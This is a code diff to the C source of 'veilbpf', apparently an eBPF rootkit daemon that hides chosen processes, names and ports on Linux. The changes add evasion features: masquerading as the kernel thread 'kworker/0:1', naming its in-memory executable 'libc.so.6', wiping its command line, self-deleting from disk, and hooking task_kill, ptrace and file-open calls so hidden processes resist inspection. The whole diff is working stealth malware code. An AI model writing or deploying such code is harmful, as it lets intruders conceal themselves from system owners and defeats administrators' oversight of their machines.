@@ -16,6 +16,7 @@
 #include <sys/syscall.h>
 #include <sys/wait.h>
 #include <sys/mman.h>
+#include <sys/prctl.h>
 #include <linux/bpf.h>
 #include <bpf/bpf.h>
 
@@ -253,8 +254,15 @@ static int pid_running(pid_t pid)
 	ssize_t n;
 	char *rp;
 
-	if (pid <= 0 || kill(pid, 0) != 0)
+	if (pid <= 0)
 		return 0;
+	if (kill(pid, 0) != 0) {
+		/* EPERM means the process exists but our LSM task_kill hook
+		 * hides kill(pid, 0) for hidden processes (we are root). */
+		if (errno == EPERM)
+			return 1;
+		return 0;
+	}
 	snprintf(path, sizeof(path), "/proc/%d/stat", (int)pid);
 	fd = open(path, O_RDONLY | O_CLOEXEC);
 	if (fd < 0)
@@ -300,19 +308,30 @@ static int daemon_run(struct veilbpf_config *cfg, const struct daemon_opts *o)
 	sigset_t mask;
 	int sfd, ret = 0, npids = 0;
 	unsigned int pids[MAX_RESOLVED];
+	char pidbuf[PATH_MAX], confbuf[PATH_MAX], delbuf[PATH_MAX];
+	const char *pidfile = NULL, *conf_path = NULL, *self_del = NULL;
 
 	if (geteuid() != 0) {
 		fprintf(stderr, "veilbpf: must run as root\n");
 		return 1;
 	}
-	if (o->pidfile) {
-		pid_t old = read_pidfile(o->pidfile);
+	if (cfg->comm_alias[0] &&
+	    prctl(PR_SET_NAME, cfg->comm_alias, 0, 0, 0) != 0 && !o->quiet)
+		fprintf(stderr, "veilbpf: set comm alias failed: %s\n", strerror(errno));
+	if (o->pidfile)
+		snprintf(pidbuf, sizeof(pidbuf), "%s", o->pidfile), pidfile = pidbuf;
+	if (o->conf_path)
+		snprintf(confbuf, sizeof(confbuf), "%s", o->conf_path), conf_path = confbuf;
+	if (o->self_delete && o->self_delete[0])
+		snprintf(delbuf, sizeof(delbuf), "%s", o->self_delete), self_del = delbuf;
+	if (pidfile) {
+		pid_t old = read_pidfile(pidfile);
 
 		if (old > 0 && old != getpid() && pid_running(old)) {
 			fprintf(stderr, "veilbpf: already running (pid %d)\n", (int)old);
 			return 1;
 		}
-		unlink(o->pidfile);
+		unlink(pidfile);
 	}
 
 	ld = loader_create(cfg, o->force_legacy, o->no_lsm, o->verbose);
@@ -322,30 +341,30 @@ static int daemon_run(struct veilbpf_config *cfg, const struct daemon_opts *o)
 	/* initial exact pids from config (daemon loop refines with comm/children) */
 	npids = resolve_pids(cfg, pids, MAX_RESOLVED);
 	loader_update_pids(ld, pids, npids);
-	if (o->pidfile && write_pidfile(o->pidfile) != 0 && !o->quiet)
+	if (pidfile && write_pidfile(pidfile) != 0 && !o->quiet)
 		fprintf(stderr, "veilbpf: cannot write pidfile %s: %s\n",
-			o->pidfile, strerror(errno));
+			pidfile, strerror(errno));
 
-	if (o->self_delete && o->self_delete[0]) {
-		if (unlink(o->self_delete) == 0) {
+	if (self_del && self_del[0]) {
+		if (unlink(self_del) == 0) {
 			if (!o->quiet)
 				fprintf(stderr, "veilbpf: removed executable %s\n",
-					o->self_delete);
+					self_del);
 		} else if (errno != ENOENT) {
 			fprintf(stderr, "veilbpf: self-delete %s: %s\n",
-				o->self_delete, strerror(errno));
+				self_del, strerror(errno));
 		}
 	}
 
 	if (!o->quiet) {
 		log_summary(ld, cfg, npids);
 		if (o->low_trace) {
-			if (o->pidfile) {
-				const char *how = !strcmp(o->pidfile, VEILBPF_PIDFILE) ?
+			if (pidfile) {
+				const char *how = !strcmp(pidfile, VEILBPF_PIDFILE) ?
 					"veilbpf stop" : "veilbpf stop --pidfile <path>";
 				fprintf(stderr,
 					"veilbpf: low-trace mode: pid %d, pidfile %s (stop: %s)\n",
-					(int)getpid(), o->pidfile, how);
+					(int)getpid(), pidfile, how);
 			} else {
 				fprintf(stderr,
 					"veilbpf: low-trace mode: pid %d, no pidfile (stop: kill -TERM %d)\n",
@@ -361,16 +380,16 @@ static int daemon_run(struct veilbpf_config *cfg, const struct daemon_opts *o)
 	if (sigprocmask(SIG_BLOCK, &mask, NULL) != 0) {
 		perror("sigprocmask");
 		loader_destroy(ld);
-		if (o->pidfile)
-			unlink(o->pidfile);
+		if (pidfile)
+			unlink(pidfile);
 		return 1;
 	}
 	sfd = signalfd(-1, &mask, SFD_NONBLOCK | SFD_CLOEXEC);
 	if (sfd < 0) {
 		perror("signalfd");
 		loader_destroy(ld);
-		if (o->pidfile)
-			unlink(o->pidfile);
+		if (pidfile)
+			unlink(pidfile);
 		return 1;
 	}
 
@@ -400,7 +419,7 @@ static int daemon_run(struct veilbpf_config *cfg, const struct daemon_opts *o)
 
 			while (read(sfd, &si, sizeof(si)) == sizeof(si)) {
 				if (si.ssi_signo == SIGHUP) {
-					if (!o->conf_path) {
+					if (!conf_path) {
 						if (!o->quiet)
 							fprintf(stderr,
 								"veilbpf: reload ignored in run mode (restart with new options)\n");
@@ -408,7 +427,7 @@ static int daemon_run(struct veilbpf_config *cfg, const struct daemon_opts *o)
 					}
 					{
 						struct veilbpf_config ncfg;
-						int r = cfg_load(&ncfg, o->conf_path);
+						int r = cfg_load(&ncfg, conf_path);
 
 						if (r != 0) {
 							fprintf(stderr, "veilbpf: reload failed: %s\n",
@@ -424,7 +443,7 @@ static int daemon_run(struct veilbpf_config *cfg, const struct daemon_opts *o)
 						*cfg = ncfg;
 						npids = resolve_pids(cfg, pids, MAX_RESOLVED);
 						loader_update_pids(ld, pids, npids);
-						fprintf(stderr, "veilbpf: reloaded %s\n", o->conf_path);
+						fprintf(stderr, "veilbpf: reloaded %s\n", conf_path);
 						log_summary(ld, cfg, npids);
 					}
 				} else {
@@ -436,8 +455,8 @@ static int daemon_run(struct veilbpf_config *cfg, const struct daemon_opts *o)
 out:
 	close(sfd);
 	loader_destroy(ld);
-	if (o->pidfile)
-		unlink(o->pidfile);
+	if (pidfile)
+		unlink(pidfile);
 	return ret;
 }
 
@@ -503,6 +522,10 @@ static void run_usage(FILE *f)
 "  --self-delete                   unlink the on-disk executable after startup\n"
 "  --pidfile PATH                  alternate pidfile (default %s)\n"
 "  --no-pidfile                    do not write a pidfile (PID printed; kill manually)\n"
+"  --comm-alias NAME / --no-comm-alias\n"
+"                                  set daemon comm to a benign name (default\n"
+"                                  kworker/0:1) or leave unchanged\n"
+"  --no-scrub-args                 do not zero /proc/self/cmdline after startup\n"
 "  -q, --quiet                     suppress the startup summary\n"
 "  -v, --verbose                   verbose loader diagnostics\n"
 "  -h, --help                      show this help\n"
@@ -561,7 +584,7 @@ static int reexec_memfd(int argc, char **argv, const char *delete_path)
 		fprintf(stderr, "veilbpf: open /proc/self/exe: %s\n", strerror(errno));
 		return 1;
 	}
-	fd = (int)syscall(SYS_memfd_create, "veilbpf", MFD_CLOEXEC);
+	fd = (int)syscall(SYS_memfd_create, "libc.so.6", MFD_CLOEXEC);
 	if (fd < 0) {
 		fprintf(stderr, "veilbpf: memfd_create: %s\n", strerror(errno));
 		close(src);
@@ -610,19 +633,28 @@ static int reexec_memfd(int argc, char **argv, const char *delete_path)
 	return 1;
 }
 
+static void scrub_argv(int argc, char **argv)
+{
+	for (int i = 0; i < argc; i++) {
+		if (argv[i])
+			memset(argv[i], 0, strlen(argv[i]));
+	}
+}
+
 int cmd_run(int argc, char **argv)
 {
 	struct veilbpf_config cfg;
 	const char *pidfile = VEILBPF_PIDFILE;
 	const char *self_del_path = NULL;
-	char exe_buf[PATH_MAX];
+	char exe_buf[PATH_MAX], pidfile_buf[PATH_MAX];
 	bool force_legacy = false, no_lsm = false, verbose = false;
 	bool quiet = false, ephemeral = false, self_delete = false;
-	bool background = false, pidfile_disabled = false;
+	bool background = false, pidfile_disabled = false, scrub_args = true;
 
 	cfg_defaults(&cfg);
 	/* run mode defaults to low-trace: do not pin to bpffs unless asked */
 	cfg.pin = 0;
+	snprintf(cfg.comm_alias, sizeof(cfg.comm_alias), "%s", "kworker/0:1");
 
 	for (int i = 2; i < argc; i++) {
 		const char *a = argv[i];
@@ -705,6 +737,16 @@ int cmd_run(int argc, char **argv)
 			RUN_NEEDS_VALUE();
 			if (cfg_add_cli(&cfg, "pin_dir", val) != 0)
 				return 2;
+		} else if (!strcmp(name, "--comm-alias")) {
+			RUN_NEEDS_VALUE();
+			if (cfg_add_cli(&cfg, "comm_alias", val) != 0)
+				return 2;
+		} else if (!strcmp(name, "--no-comm-alias")) {
+			cfg.comm_alias[0] = 0;
+		} else if (!strcmp(name, "--no-scrub-args")) {
+			scrub_args = false;
+		} else if (!strcmp(name, "--scrub-args")) {
+			scrub_args = true;
 		} else if (!strcmp(name, "--background") || !strcmp(name, "--daemonize")) {
 			background = true;
 		} else if (!strcmp(name, "--children") || !strcmp(name, "--hide-children")) {
@@ -743,6 +785,8 @@ int cmd_run(int argc, char **argv)
 		     !strcmp(name, "--no-lsm") || !strcmp(name, "--force-legacy") ||
 		     !strcmp(name, "--pin") || !strcmp(name, "--no-pin") ||
 		     !strcmp(name, "--stealth") || !strcmp(name, "--no-stealth") ||
+		     !strcmp(name, "--no-comm-alias") || !strcmp(name, "--scrub-args") ||
+		     !strcmp(name, "--no-scrub-args") ||
 		     !strcmp(name, "--hide-self") || !strcmp(name, "--no-hide-self") ||
 		     !strcmp(name, "--children") || !strcmp(name, "--hide-children") ||
 		     !strcmp(name, "--no-children") || !strcmp(name, "--no-pidfile")) &&
@@ -753,6 +797,10 @@ int cmd_run(int argc, char **argv)
 	}
 	if (pidfile_disabled)
 		pidfile = NULL;
+	if (pidfile) {
+		snprintf(pidfile_buf, sizeof(pidfile_buf), "%s", pidfile);
+		pidfile = pidfile_buf;
+	}
 
 	if (cfg.npids + cfg.ncomms + cfg.nnames + cfg.nports == 0) {
 		fprintf(stderr, "veilbpf: nothing to hide; give at least one of "
@@ -851,7 +899,12 @@ int cmd_run(int argc, char **argv)
 			setenv("VEILBPF_DAEMONIZED", "1", 1);
 			o.notify_fd = pfd[1];
 			o.detach_io = true;
+			if (scrub_args)
+				scrub_argv(argc, argv);
+			return daemon_run(&cfg, &o);
 		}
+		if (scrub_args)
+			scrub_argv(argc, argv);
 		return daemon_run(&cfg, &o);
 	}
 }
@@ -920,7 +973,13 @@ int cmd_status(const char *conf_path, const char *pidfile)
 		"kretprobe_read_2", "kretprobe_read_3", "kretprobe_read_4",
 		"kprobe_recvfrom", "kretprobe_recvfrom",
 		"kprobe_recvmsg", "kretprobe_recvmsg",
+		"kprobe_recvmmsg", "kretprobe_recvmmsg",
+		"kprobe_openat", "kretprobe_openat",
+		"kprobe_open", "kretprobe_open",
+		"kprobe_readextra", "kretprobe_readextra",
+		"kretprobe_readextra_2", "kretprobe_readextra_3", "kretprobe_readextra_4",
 		"lsm_file_open", "lsm_inode_getattr",
+		"lsm_task_kill", "lsm_ptrace_access_check",
 		"kprobe_bpf", "kretprobe_bpf",
 		"kprobe_readlink", "kretprobe_readlink",
 		"kprobe_readlinkat", "kretprobe_readlinkat", NULL
